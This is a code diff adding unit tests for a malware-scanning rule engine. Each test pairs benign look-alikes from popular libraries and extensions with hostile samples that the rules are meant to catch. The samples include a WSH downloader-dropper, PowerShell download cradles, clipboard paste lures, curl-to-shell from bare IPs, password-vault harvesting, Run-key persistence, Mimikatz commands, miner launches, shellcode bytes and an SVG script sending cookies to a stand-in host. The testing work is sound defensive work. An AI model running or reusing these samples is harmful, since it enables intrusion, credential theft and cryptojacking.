@@ -218,7 +218,8 @@ function macho(...strings) {
   return Uint8Array.from([...head, ...Buffer.from('\0' + strings.join('\0') + '\0', 'latin1')]);
 }
 const severityOf = (bytes, tag, name) => {
-  const hit = YaraEngine.scan(bytes, rules, { context: { formatTag: tag } }).find(r => r.ruleName === name);
+  const buf = typeof bytes === 'string' ? Uint8Array.from(Buffer.from(bytes, 'latin1')) : bytes;
+  const hit = YaraEngine.scan(buf, rules, { context: { formatTag: tag } }).find(r => r.ruleName === name);
   return hit ? hit.meta.severity : null;
 };
 
@@ -415,4 +416,196 @@ test('ClickOnce_FullTrust_Requested: an unrestricted PermissionSet, not one unre
   const full = '<assembly><trustInfo><security><applicationRequestMinimum><PermissionSet Unrestricted="true" ID="FullTrust" />'
     + '</applicationRequestMinimum></security></trustInfo></assembly>';
   assert.ok(fired(full, 'clickonce').has('ClickOnce_FullTrust_Requested'));
+});
+
+// ── Scripts and the files packages are made of ──────────────────────────────
+// Each case below is a shape found in the files of popular browser
+// extensions, npm packages, Store packages and installers, next to the
+// construct the rule is for.
+
+test('WSH JavaScript rules: an old-IE XMLHTTP fallback is not a dropper', () => {
+  // jQuery 1.x / Backbone / AngularJS 1.0: ActiveX XHR, RegExp#exec, a .run( method.
+  const lib = 'function createXHR(){try{return new window.ActiveXObject("Microsoft.XMLHTTP")}catch(e){}'
+    + 'try{return new ActiveXObject("MSXML2.XMLHTTP.3.0")}catch(e){}} var m=re.exec(s); queue.run(cb);';
+  const hits = fired(lib, 'plaintext');
+  assert.ok(!hits.has('JS_ActiveX_With_XMLHttp'));
+  assert.ok(!hits.has('JS_WSH_Dropper'));
+  const dropper = 'var x=new ActiveXObject("MSXML2.XMLHTTP");x.open("GET","http://x.invalid/a.exe",false);x.send();'
+    + 'var s=new ActiveXObject("ADODB.Stream");s.Open();s.Type=1;s.Write(x.ResponseBody);s.SaveToFile(p,2);'
+    + 'new ActiveXObject("WScript.Shell").Run(p,0);';
+  assert.equal(severityOf(dropper, 'js', 'JS_ActiveX_With_XMLHttp'), 'critical');
+  assert.equal(severityOf(dropper, 'js', 'JS_WSH_Dropper'), 'high');
+  // Running a command through WScript.Shell with no download is high, not critical.
+  assert.equal(severityOf('var w=new ActiveXObject("WScript.Shell"); var f=new ActiveXObject("Scripting.FileSystemObject"); w.Run("sc start svc",0,true);', 'plaintext', 'JS_WSH_Dropper'), 'high');
+});
+
+test('JS_Clipboard_Paste_Lure: a copy button is not paste-jacking', () => {
+  const copyButton = 'btn.onclick=()=>{navigator.clipboard.writeText(code.textContent)}; '
+    + 'document.addEventListener("paste",e=>{const t=e.clipboardData.getData("text")}); document.execCommand("copy");';
+  assert.ok(!fired(copyButton, 'js').has('JS_Clipboard_Paste_Lure'));
+  const clickfix = 'navigator.clipboard.writeText("powershell -w hidden -c \\"iwr https://x.invalid/a.ps1|iex\\"");';
+  assert.ok(fired(clickfix, 'html').has('JS_Clipboard_Paste_Lure'));
+  const lure = '<p>Press Windows Key + R, then Ctrl + V and Enter</p><script>navigator.clipboard.writeText(cmd)</script>';
+  assert.ok(fired(lure, 'html').has('JS_Clipboard_Paste_Lure'));
+});
+
+test('PasswordManager_DB_Reference: a product name is not a vault', () => {
+  // KeePassXC-Browser's pages, an ad blocker's rules, a password manager's own core.
+  for (const text of ['Connect KeePassXC-Browser to KeePassXC and open your .kdbx database',
+    '{"domains":["dashlane.com","roboform.com","keepersecurity.com","stickypassword.com"]}']) {
+    assert.ok(!fired(text, 'plaintext').has('PasswordManager_DB_Reference'), text);
+  }
+  assert.ok(fired('Get-ChildItem $env:USERPROFILE -Recurse -Include *.kdbx | Compress-Archive -DestinationPath x.zip', 'ps1').has('PasswordManager_DB_Reference'));
+  assert.ok(fired('copy "%APPDATA%\\Bitwarden\\data.json" "%TEMP%\\b.json"', 'bat').has('PasswordManager_DB_Reference'));
+});
+
+test('VBS_Registry_Persistence: a Run key, not any RegWrite', () => {
+  assert.ok(!fired('Set s = CreateObject("WScript.Shell")\ns.RegWrite "HKCU\\Software\\Vendor\\App\\Theme", "dark"', 'vbs').has('VBS_Registry_Persistence'));
+  assert.equal(severityOf('s.RegWrite "HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\upd", p', 'vbs', 'VBS_Registry_Persistence'), 'high');
+  assert.ok(fired('wsh.RegWrite("HKCU\\\\Software\\\\Microsoft\\\\Windows\\\\CurrentVersion\\\\Run\\\\upd", p)', 'plaintext').has('VBS_Registry_Persistence'),
+    'the JScript spelling, with escaped backslashes');
+});
+
+test('PowerShell_Download_Cradle: an alias list in a highlighter is not a cradle', () => {
+  // prism-powershell / highlight.js keyword lists.
+  assert.ok(!fired('alias:/\\b(?:ac|cat|gc|iex|ii|ipal|irm|iwmi|iwr|kill)\\b/i', 'plaintext').has('PowerShell_Download_Cradle'));
+  assert.ok(!fired("'gsn gsnp gsv gtz gu gv gwmi h history icm iex ihy ii ipal ipcsv ipmo ipsn irm ise iwmi iwr kill'", 'plaintext').has('PowerShell_Download_Cradle'));
+  // uBlock Origin's own ClickFix detector: regex source naming the cradle.
+  assert.ok(!fired('(^|\\\\)powershell(\\.exe)? .*?\\biex\\(|(^|\\\\)powershell(\\.exe)? .+?\\bDownloadString\\b', 'plaintext').has('PowerShell_Download_Cradle'));
+  assert.ok(fired("IEX (New-Object Net.WebClient).DownloadString('http://x.invalid/a.ps1')", 'ps1').has('PowerShell_Download_Cradle'));
+  assert.ok(fired('iwr http://x.invalid/a.ps1 -UseBasicParsing | iex', 'ps1').has('PowerShell_Download_Cradle'));
+  assert.ok(fired('iex(irm https://x.invalid/a)', 'bat').has('PowerShell_Download_Cradle'));
+});
+
+test('PowerShell_Credential_Theft and WSF_MultiEngine_Script: their syntax, not their words', () => {
+  // 1Password's background script; a public-suffix list.
+  assert.ok(!fired('{"passkey-get-credential-request":1,"GPSValidateCredentialsRequest":2}', 'plaintext').has('PowerShell_Credential_Theft'));
+  assert.ok(fired('$c = Get-Credential; $ctx.ValidateCredentials($c.UserName, $p)', 'ps1').has('PowerShell_Credential_Theft'));
+  assert.ok(!fired('name<jobs,jp>ac,ad,co <script src="x.js"></script> language=', 'plaintext').has('WSF_MultiEngine_Script'));
+  assert.ok(fired('<package><job id="a"><script language="JScript">WScript.Echo(1)</script></job></package>', 'wsf').has('WSF_MultiEngine_Script'));
+});
+
+test('miner rules: a blocklist entry is not a miner; and they stay fast on long runs of [\\w.-]', () => {
+  const blocklist = '||coinhive.com^$third-party\n||xmrpool.net^$third-party\nnicehash.com,cobaltstrike.com,minergate.com\n';
+  const hits = fired(blocklist, 'plaintext');
+  for (const r of ['Crypto_Miner_Indicators', 'Java_Cryptominer', 'PostEx_Tool_Reference']) assert.ok(!hits.has(r), r);
+  assert.ok(fired('xmrig.exe -o pool.supportxmr.com:443 -u 4AbC --donate-level 1', 'bat').has('Crypto_Miner_Indicators'));
+  assert.ok(fired('{"url":"xmr-eu1.nanopool.org:14433"}', 'json').has('Crypto_Miner_Indicators'));
+  assert.ok(fired('var miner = new CoinHive.Anonymous("key"); miner.start();', 'js').has('Crypto_Miner_Indicators'));
+  assert.ok(fired('stratum+tcp://203.0.113.9:3333', 'plaintext').has('Crypto_Miner_Indicators'));
+  assert.ok(fired('Invoke-Mimikatz -DumpCreds; .\\SharpHound.exe -c All', 'ps1').has('PostEx_Tool_Reference'));
+  // An SVG icon's path data (wappalyzer's OpenResty.svg is 250 KB of it).
+  const path = '<svg><path d="M' + Array.from({ length: 20000 }, (_, i) => `${i}.5619H22.05V30.559`).join('') + 'Z"/></svg>';
+  const t0 = Date.now();
+  fired(path, 'svg');
+  assert.ok(Date.now() - t0 < 5000, 'scanned in ' + (Date.now() - t0) + ' ms');
+});
+
+test('Java rules on text: Java class names, not English words', () => {
+  // A JS bundle with Robot, Clipboard, Socket and keyPressed in it.
+  const js = 'class Robot{} const Clipboard=navigator.clipboard; new WebSocket(u); el.on("keyPressed",f); keyReleased(); Webcam';
+  assert.ok(!fired(js, 'plaintext').has('Java_Network_RAT'));
+  const src = 'import java.awt.Robot;\nimport java.net.Socket;\nBufferedImage i = new Robot().createScreenCapture(r);';
+  assert.ok(fired(src, 'plaintext').has('Java_Network_RAT'));
+  assert.ok(!fired('mining monero hashrate nicehash', 'plaintext').has('Java_Cryptominer'), 'Java_Cryptominer reads a JAR');
+});
+
+test('CMD_Caret_Obfuscation: a caret-split word, not carets between bytes of a font', () => {
+  const font = Uint8Array.from([0x00, 0x13, 0x56, 0x5E, 0x49, 0x5E, 0x55, 0x5E, 0x63, 0x5E, 0x6B, 0x5E, 0x77, 0x88, 0x01]);
+  assert.ok(!fired(font, 'plaintext').has('CMD_Caret_Obfuscation'));
+  assert.ok(fired('c^m^d /c p^o^w^e^r^s^h^e^l^l -c x', 'bat').has('CMD_Caret_Obfuscation'));
+  assert.ok(fired('set x= s^t^a^r^t^u^p & echo', 'bat').has('CMD_Caret_Obfuscation'));
+});
+
+test('encoding rules: a PE header in base64, not four letters of a signature', () => {
+  // Chrome's _metadata/verified_contents.json: base64 signatures, one starting TVpQ by chance.
+  assert.ok(!fired('{"signature":"TVpQx7Fk2pLq9w0Zr8VbN1cYt5Hs3Ga6Ue4Do2Ji7Kl8Mn9Pq0Rs1Tu2Vw3Xy4Za5"}', 'json').has('Encoded_Base64_PE_Header'));
+  assert.ok(fired('TVqQAAMAAAAEAAAA//8AALgAAAAAAAAAQAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAgAAAAA4fug4AtAnNIbgBTM0h', 'plaintext').has('Encoded_Base64_PE_Header'));
+  // .NET's own System.IO.Compression.dll names its types.
+  assert.ok(!fired(pe('System.IO.Compression', 'DeflateStream', 'GZipStream', 'IO.MemoryStream', 'FromBase64String'), 'pe').has('Stacked_Encoding_Indicators'));
+  assert.ok(!fired('using System.IO.Compression; new GZipStream(new IO.MemoryStream(b), CompressionMode.Decompress)', 'plaintext').has('Stacked_Encoding_Indicators'));
+  assert.ok(fired('$b=[Convert]::FromBase64String($s); $g=New-Object IO.Compression.GZipStream((New-Object IO.MemoryStream(,$b)),0)', 'ps1').has('Stacked_Encoding_Indicators'));
+  // A crypto table in a source map has a register-zeroing pair by chance.
+  const table = 'var T=[' + Array.from({ length: 64 }, (_, i) => '0x' + ((i * 37 + 11) & 255).toString(16).padStart(2, '0')).join(', ') + ', 0x31, 0xc0, 0x55];';
+  assert.ok(!fired(table, 'plaintext').has('General_Hex_Encoded_Shellcode'));
+  const sc = 'buf = [0xfc, 0xe8, 0x82, 0x00, 0x00, 0x00, 0x60, 0x89, 0xe5, 0x31, 0xc0, 0x64, 0x8b, 0x50, 0x30, 0x8b, 0x52, 0x0c]';
+  assert.ok(fired(sc, 'py').has('General_Hex_Encoded_Shellcode'));
+});
+
+test('SVG and HTML rules: what the script or the iframe does', () => {
+  // An empty <script/> a browser extension left in a saved icon; Inkscape's mesh-gradient polyfill.
+  assert.ok(!fired('<svg xmlns="http://www.w3.org/2000/svg"><script xmlns=""/><rect/></svg>', 'svg').has('SVG_Embedded_Script'));
+  const polyfill = '<svg><script id="mesh_polyfill" type="text/javascript">!function(){const t="http://www.w3.org/2000/svg";'
+    + 'if(document.createElementNS(t,"meshgradient").x)return;}();</script></svg>';
+  assert.ok(!fired(polyfill, 'svg').has('SVG_Embedded_Script'));
+  assert.ok(fired('<svg><script>fetch("https://x.invalid/c?"+document.cookie)</script></svg>', 'svg').has('SVG_Embedded_Script'));
+  assert.ok(fired('<svg><script>window.location="https://x.invalid/"</script></svg>', 'svg').has('SVG_Embedded_Script'));
+  // uBlock Origin's logger page: an iframe, and display:none on something else.
+  assert.ok(!fired('<iframe id="popupContainer"></iframe><style>.hidden{display:none}</style>', 'html').has('HTML_Invisible_Iframe'));
+  assert.ok(fired('<iframe src="https://x.invalid/" style="display:none"></iframe>', 'html').has('HTML_Invisible_Iframe'));
+  assert.ok(fired('<iframe src="https://x.invalid/" width="0" height="0"></iframe>', 'html').has('HTML_Invisible_Iframe'));
+  assert.ok(fired('<div style="display:none"><iframe src="https://x.invalid/"></iframe></div>', 'html').has('HTML_Invisible_Iframe'),
+    'an iframe hidden by the element around it');
+  // A script loaded into the SVG from elsewhere: what it does is not in the file.
+  assert.ok(fired('<svg><script xlink:href="https://x.invalid/a.js"/></svg>', 'svg').has('SVG_Embedded_Script'));
+});
+
+test('WASM rules: Argon2 is a password hash; a network import is worth a look, not a verdict', () => {
+  assert.ok(!fired('\0asm argon2_hash argon2id_hash_raw', 'wasm').has('WASM_Cryptominer_Imports'));
+  assert.ok(fired('\0asm cryptonight_hash', 'wasm').has('WASM_Cryptominer_Imports'));
+  assert.equal(severityOf('\0asm __wbg_fetch_1234', 'wasm', 'WASM_Network_Bridge_Imports'), 'medium');
+});
+
+test('installer and document rules: being an MSI or an Office file with an embedded object is not a finding', () => {
+  // Every MSI: OLE header, summary information, a CustomAction table, a URL, a PE in a cabinet.
+  const msi = Uint8Array.from([0xD0, 0xCF, 0x11, 0xE0, 0xA1, 0xB1, 0x1A, 0xE1,
+    ...Buffer.from('S\0u\0m\0m\0a\0r\0y\0I\0n\0f\0o\0r\0m\0a\0t\0i\0o\0n\0 CustomAction ServiceInstall https://example.com MZ\x90\0 This program cannot be run in DOS mode', 'latin1')]);
+  for (const name of ['MSI_Network_Indicators', 'MSI_Service_Install']) {
+    const s = severityOf(msi, 'msi', name);
+    assert.ok(s === 'info', name + ' is context, not evidence: ' + s);
+  }
+  // No rule rates the package for being one; its custom actions are rated
+  // by the MSI renderer (tests/unit/msi-custom-actions.test.js).
+  const worst = Array.from(YaraEngine.scan(msi, rules, { context: { formatTag: 'msi' } }), r => r.meta.severity);
+  assert.ok(!worst.some(s => s === 'medium' || s === 'high' || s === 'critical'), worst.join(' '));
+  // A ZIP local header inside a legacy Office file is how it embeds an OOXML object.
+  const lfh = Uint8Array.from([0x50, 0x4B, 0x03, 0x04, 20, 0, 0, 0, 8, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 0, 9, 0, 0, 0,
+    ...Buffer.from('word/x.xml', 'latin1')]);
+  const doc = Uint8Array.from([0xD0, 0xCF, 0x11, 0xE0, ...new Uint8Array(60), ...lfh]);
+  assert.ok(!fired(doc, 'doc').has('Embedded_ZIP_In_Non_Archive'));
+  assert.ok(fired(Uint8Array.from([0x89, 0x50, 0x4E, 0x47, ...new Uint8Array(60), ...lfh]), 'image').has('Embedded_ZIP_In_Non_Archive'));
+});
+
+test('tightened rules keep the shapes droppers use', () => {
+  // A cryptojacking script fetches the XMRig release; a pool host with its port.
+  assert.ok(fired('wget -q https://github.com/xmrig/xmrig/releases/download/v6.21.0/xmrig-6.21.0-linux-static-x64.tar.gz', 'bash').has('Crypto_Miner_Indicators'));
+  assert.ok(fired('"url": "gulf.moneroocean.stream:10128"', 'plaintext').has('Crypto_Miner_Indicators'));
+  assert.ok(!fired('||moneroocean.stream^\n||c3pool.com^', 'plaintext').has('Crypto_Miner_Indicators'));
+  // Invoke-Expression with its parameter name.
+  assert.ok(fired("Invoke-Expression -Command (New-Object Net.WebClient).DownloadString('http://x.invalid/a')", 'ps1').has('PowerShell_Download_Cradle'));
+  // An SVG that writes markup into the page.
+  assert.ok(fired('<svg><script>document.body.innerHTML = decodeURIComponent(p)</script></svg>', 'svg').has('SVG_Embedded_Script'));
+  assert.ok(fired('<svg><script>window["location"]="https://x.invalid/"</script></svg>', 'svg').has('SVG_Embedded_Script'));
+  // A tool name in UTF-16 text (a PowerShell script saved as Unicode).
+  const u16 = Uint8Array.from(Buffer.from('.\\SharpHound.exe -c All', 'utf16le'));
+  assert.ok(fired(u16, 'plaintext').has('PostEx_Tool_Reference'));
+});
+
+test('LOLBAS_LongTail_CodeExec: dotnet running a DLL, not a developer building a project', () => {
+  // PowerShell's ResGen/Program.cs, now read as code rather than as another language.
+  assert.ok(!fired("// We are assuming resgen is run with 'dotnet run pathToResx'\n", 'js').has('LOLBAS_LongTail_CodeExec'));
+  assert.ok(!fired('dotnet build -c Release && dotnet test', 'bash').has('LOLBAS_LongTail_CodeExec'));
+  assert.ok(fired('dotnet.exe C:\\Users\\Public\\payload.dll', 'bat').has('LOLBAS_LongTail_CodeExec'));
+  assert.ok(fired('dotnet exec %TEMP%\\x.dll', 'bat').has('LOLBAS_LongTail_CodeExec'));
+});
+
+test('Bash pipe-to-shell: an installer from the vendor\'s domain is worth a look; from a bare IP it is a dropper', () => {
+  // PowerShell's own install-powershell.sh, a README's install line.
+  const install = 'bash <(curl -s https://raw.githubusercontent.com/PowerShell/PowerShell/master/tools/install-powershell.sh)\n'
+    + 'curl -fsSL https://deb.nodesource.com/setup_lts.x | sudo -E bash -';
+  assert.equal(severityOf(install, 'bash', 'Bash_Live_Fetch_Pipe_Shell'), 'medium');
+  assert.ok(!fired(install, 'bash').has('Bash_Fetch_Pipe_Shell_IP_Host'));
+  assert.ok(fired('curl -s http://198.51.100.7:8080/x.sh | sh', 'bash').has('Bash_Fetch_Pipe_Shell_IP_Host'));
+  assert.ok(fired('wget -qO- http://198.51.100.7/a | sudo bash', 'plaintext').has('Bash_Fetch_Pipe_Shell_IP_Host'));
+  assert.ok(fired('bash <(curl -fsSL http://198.51.100.7/i.sh)', 'bash').has('Bash_Fetch_Pipe_Shell_IP_Host'));
 });
